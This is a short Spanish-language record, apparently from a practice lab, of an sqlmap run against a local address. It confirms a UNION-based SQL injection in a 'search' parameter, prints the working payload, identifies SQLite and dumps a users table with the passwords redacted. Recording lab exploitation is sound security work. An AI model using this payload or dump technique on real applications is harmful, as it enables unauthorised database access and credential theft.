@@ -1,0 +1,21 @@
+BDLITE - Confirmacion y volcado de la tabla users con sqlmap
+Objetivo: http://172.17.0.2/assets.php?search=core
+Fecha: 2026-12-02
+
+Parameter: search (GET)
+    Type: UNION query
+    Title: Generic UNION query (NULL) - 5 columns
+    Payload: search=core' UNION ALL SELECT NULL,NULL,CHAR(113,107,98,107,113)||CHAR(119,76,106,115,103,74,71,118,71,111,85,71,115,81,119,72,80,88,106,65,79,122,78,84,86,108,76,112,72,90,121,107,90,76,117,114,85,82,122,79)||CHAR(113,98,120,106,113),NULL,NULL-- snEn
+[16:30:17] [INFO] the back-end DBMS is SQLite
+back-end DBMS: SQLite
+Database: <current>
+Table: users
+[2 entries]
++----+---------------+------------------------+----------+
+| id | role          | password               | username |
++----+---------------+------------------------+----------+
+| 1  | Administrator | REDACTADO              | admin    |
+| 2  | Developer     | REDACTADO              | devuser  |
++----+---------------+------------------------+----------+
+
+Nota: las contraseñas se han redactado para esta publicación.
